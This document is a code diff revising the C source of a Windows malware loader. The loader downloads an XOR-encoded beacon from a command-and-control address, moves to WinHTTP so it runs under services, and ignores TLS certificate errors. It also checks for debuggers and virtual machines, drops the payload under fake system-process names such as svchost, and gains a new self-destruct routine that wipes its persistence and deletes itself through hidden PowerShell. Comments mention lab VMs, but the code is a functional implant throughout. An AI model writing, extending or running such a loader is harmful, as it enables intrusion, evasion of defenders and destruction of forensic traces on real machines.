@@ -1,17 +1,22 @@
 #include <windows.h>
-#include <wininet.h>
+#include <winhttp.h>
 #include <wincrypt.h>
 #include <stdio.h>
+#include <stdlib.h>
+#include <process.h>
 
-#pragma comment(lib, "wininet.lib")
+#pragma comment(lib, "winhttp.lib")
 #pragma comment(lib, "crypt32.lib")
 
-// === CONFIGURACIÓN ===
+// === CONFIGURATION ===
 #define C2_URL "http://{lhost}:{lport}/s/beacon_windows.enc"
+#define C2_HOST_A "{lhost}"
+#define C2_PORT {lport}
+#define C2_PATH L"/s/beacon_windows.enc"
 #define XOR_KEY 0x33
-#define MAX_PAYLOAD_SIZE (1024 * 1024 * 64)  // 64 MB
+#define MAX_PAYLOAD_SIZE (1024 * 1024 * 10)  // 10 MB
 
-// === ESTRUCTURAS Y HELLGATE (solo para evasión de análisis) ===
+// === STRUCTURES AND HELLGATE (for analysis evasion only) ===
 typedef struct _UNICODE_STRING {
     USHORT Length;
     USHORT MaximumLength;
@@ -44,6 +49,64 @@ typedef struct _PEB {
     PVOID Reserved3[2];
     PPEB_LDR_DATA Ldr;
 } PEB, *PPEB;
+
+void selfDestruct();
+
+void selfDestruct() {
+    printf("[*] Initiating self-destruct...\n");
+    fflush(stdout);
+    
+    char exePath[MAX_PATH];
+    if (!GetModuleFileNameA(NULL, exePath, MAX_PATH)) {
+        printf("[-] Failed to get executable path\n");
+        return;
+    }
+    
+    // Eliminar del registro
+    HKEY hKey;
+    if (RegOpenKeyExA(HKEY_CURRENT_USER, 
+        "Software\\Microsoft\\Windows\\CurrentVersion\\Run", 
+        0, KEY_SET_VALUE, &hKey) == ERROR_SUCCESS) {
+        RegDeleteValueA(hKey, "SystemMaintenance");
+        RegCloseKey(hKey);
+    }
+    
+    // Eliminar tarea programada
+    system("schtasks /delete /tn \"SystemMaintenanceTask\" /f > nul 2>&1");
+    
+    // Preparar comando PowerShell robusto, ESCAPADO PARA BASH
+    char cmd[2048];
+    snprintf(cmd, sizeof(cmd),
+        "cmd.exe /c "
+        "timeout /t 3 > nul & "
+        "powershell -Command \""
+            "$ErrorActionPreference='SilentlyContinue'; "
+            "for($i=0; $i -lt 5; $i++){ "
+                "Start-Sleep -Seconds 2; "
+                "try{ Remove-Item -Force -Path '%s' -ErrorAction Stop; exit } catch{} "
+            "}; "
+            "Remove-ItemProperty -Path 'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' -Name 'SystemMaintenance' -ErrorAction SilentlyContinue"
+        "\" > nul 2>&1",
+        exePath);
+    
+    STARTUPINFOA si = {0};
+    PROCESS_INFORMATION pi = {0};
+    si.cb = sizeof(si);
+    
+    if (CreateProcessA(NULL, cmd, NULL, NULL, FALSE, 
+                      CREATE_NO_WINDOW | DETACHED_PROCESS,
+                      NULL, NULL, &si, &pi)) {
+        CloseHandle(pi.hThread);
+        CloseHandle(pi.hProcess);
+    } else {
+        printf("[-] Failed to spawn cleanup process\n");
+    }
+    
+    printf("[+] Self-destruct sequence activated. Exiting now...\n");
+    fflush(stdout);
+    
+    ExitProcess(0);
+}
 
 HMODULE GetNtdllBase() {
     PEB* peb;
@@ -83,8 +146,8 @@ HMODULE GetNtdllBase() {
 BOOL anti_analysis() {
     if (IsDebuggerPresent()) return TRUE;
 
-    // Escape hatch for lab VMs: set LZ_ALLOW_VM=1 to skip the BIOS
-    // vendor check only (debugger, uptime and RAM checks stay active).
+    // Escape hatch for lab VMs: LZ_ALLOW_VM=1 skips the BIOS vendor check
+    // (matches the loader escape so two-stage delivery works on gyms).
     char allowBuf[8] = {0};
     DWORD allowSize = sizeof(allowBuf);
     if (RegGetValueA(HKEY_CURRENT_USER, "Environment", "LZ_ALLOW_VM", RRF_RT_REG_SZ, NULL, allowBuf, &allowSize) == ERROR_SUCCESS
@@ -93,11 +156,11 @@ BOOL anti_analysis() {
     }
 
     HKEY hKey;
-    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\\\DESCRIPTION\\\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
+    if (RegOpenKeyExA(HKEY_LOCAL_MACHINE, "HARDWARE\\DESCRIPTION\\System", 0, KEY_READ, &hKey) == ERROR_SUCCESS) {
         char buffer[256];
         DWORD size = sizeof(buffer);
         if (RegQueryValueExA(hKey, "SystemBiosVersion", NULL, NULL, (LPBYTE)buffer, &size) == ERROR_SUCCESS) {
-            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "QEMU") || strstr(buffer, "XEN")) {
+            if (strstr(buffer, "VMWARE") || strstr(buffer, "VBOX") || strstr(buffer, "XEN")) {
                 RegCloseKey(hKey);
                 return TRUE;
             }
@@ -129,34 +192,62 @@ BOOL base64_decode(LPCSTR input, DWORD input_len, BYTE** output, DWORD* output_l
 }
 
 // === DESCARGA ===
+// WinHttp (not WinInet): WinInet is unsupported in session 0 services
+// (WinRM, scheduled tasks) and silently fails there. Session 0 safe.
 HGLOBAL download_payload() {
-    Sleep(rand() % 15000 + 10000);  // Jitter 10-25 seg
+    wchar_t whost[256];
+    size_t hostLen = strlen(C2_HOST_A);
+    if (hostLen >= sizeof(whost) / sizeof(wchar_t)) return NULL;
+    mbstowcs(whost, C2_HOST_A, hostLen);
+    whost[hostLen] = 0;
 
-    HINTERNET hInt = InternetOpenA("Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
-                                   INTERNET_OPEN_TYPE_DIRECT, NULL, NULL, 0);
-    if (!hInt) return NULL;
+    HINTERNET hSession = WinHttpOpen(L"Mozilla/5.0 (Windows NT 10.0; Win64; x64)",
+                                     WINHTTP_ACCESS_TYPE_DEFAULT_PROXY,
+                                     WINHTTP_NO_PROXY_NAME, WINHTTP_NO_PROXY_BYPASS, 0);
+    if (!hSession) return NULL;
 
-    HINTERNET hConn = InternetOpenUrlA(hInt, C2_URL, NULL, 0,
-                                       INTERNET_FLAG_RELOAD | INTERNET_FLAG_NO_CACHE_WRITE, 0);
-    if (!hConn) { InternetCloseHandle(hInt); return NULL; }
+    HINTERNET hConnect = WinHttpConnect(hSession, whost, (USHORT)C2_PORT, 0);
+    if (!hConnect) { WinHttpCloseHandle(hSession); return NULL; }
 
-    char* buffer = (char*)HeapAlloc(GetProcessHeap(), 0, MAX_PAYLOAD_SIZE);
-    if (!buffer) { InternetCloseHandle(hConn); InternetCloseHandle(hInt); return NULL; }
-
-    DWORD total = 0;
-    DWORD read;
-    BOOL success = FALSE;
-
-    while (InternetReadFile(hConn, buffer + total, 4096, &read) && read > 0) {
-        total += read;
-        if (total >= MAX_PAYLOAD_SIZE) break;
+    DWORD flags = (C2_PORT == 443) ? WINHTTP_FLAG_SECURE : 0;
+    HINTERNET hRequest = WinHttpOpenRequest(hConnect, L"GET", C2_PATH, NULL,
+                                            WINHTTP_NO_REFERER, WINHTTP_DEFAULT_ACCEPT_TYPES, flags);
+    if (!hRequest) { WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession); return NULL; }
+    if (flags) {
+        DWORD sec_flags = SECURITY_FLAG_IGNORE_CERT_CN_INVALID | SECURITY_FLAG_IGNORE_CERT_DATE_INVALID |
+                          SECURITY_FLAG_IGNORE_UNKNOWN_CA | SECURITY_FLAG_IGNORE_CERT_WRONG_USAGE;
+        WinHttpSetOption(hRequest, WINHTTP_OPTION_SECURITY_FLAGS, &sec_flags, sizeof(sec_flags));
+    }
+    if (!WinHttpSendRequest(hRequest, WINHTTP_NO_ADDITIONAL_HEADERS, 0,
+                            WINHTTP_NO_REQUEST_DATA, 0, 0, 0)) {
+        WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
+        return NULL;
+    }
+    if (!WinHttpReceiveResponse(hRequest, NULL)) {
+        WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
+        return NULL;
     }
 
-    success = (total > 0);
-    InternetCloseHandle(hConn);
-    InternetCloseHandle(hInt);
+    char* buffer = (char*)HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, MAX_PAYLOAD_SIZE);
+    if (!buffer) {
+        WinHttpCloseHandle(hRequest); WinHttpCloseHandle(hConnect); WinHttpCloseHandle(hSession);
+        return NULL;
+    }
 
-    if (!success || total == 0) {
+    DWORD total = 0;
+    DWORD dwSize = 0;
+    while (WinHttpQueryDataAvailable(hRequest, &dwSize) && dwSize > 0) {
+        if (total + dwSize >= MAX_PAYLOAD_SIZE) break;
+        DWORD dwRead = 0;
+        if (!WinHttpReadData(hRequest, buffer + total, dwSize, &dwRead) || dwRead == 0) break;
+        total += dwRead;
+        dwSize = 0;
+    }
+    WinHttpCloseHandle(hRequest);
+    WinHttpCloseHandle(hConnect);
+    WinHttpCloseHandle(hSession);
+
+    if (total == 0) {
         HeapFree(GetProcessHeap(), 0, buffer);
         return NULL;
     }
@@ -172,6 +263,7 @@ HGLOBAL download_payload() {
     HeapFree(GetProcessHeap(), 0, buffer);
     return hMem;
 }
+
 
 // === MAIN ===
 int main() {
@@ -204,7 +296,7 @@ int main() {
         return 1;
     }
 
-    // Nombre aleatorio más realista
+    // More realistic random name
     char target_path[MAX_PATH];
     const char* prefixes[] = { "svchost", "dllhost", "msiexec", "wmiprvse", "spoolsv" };
     sprintf(target_path, "%s%s.exe", temp_path, prefixes[rand() % 5]);
@@ -220,7 +312,7 @@ int main() {
     BOOL success = WriteFile(hFile, raw_payload, raw_len, &written, NULL);
     CloseHandle(hFile);
 
-    // Liberar payload DESPUÉS de escribir
+    // Free payload AFTER writing
     HeapFree(GetProcessHeap(), 0, raw_payload);
 
 
@@ -236,6 +328,7 @@ int main() {
         Sleep(2000);  // Esperar a que el beacon inicie
         exec_ok = TRUE;
     }
-
+    Sleep(3000); 
+    selfDestruct();
     return exec_ok ? 0 : 1;
 }
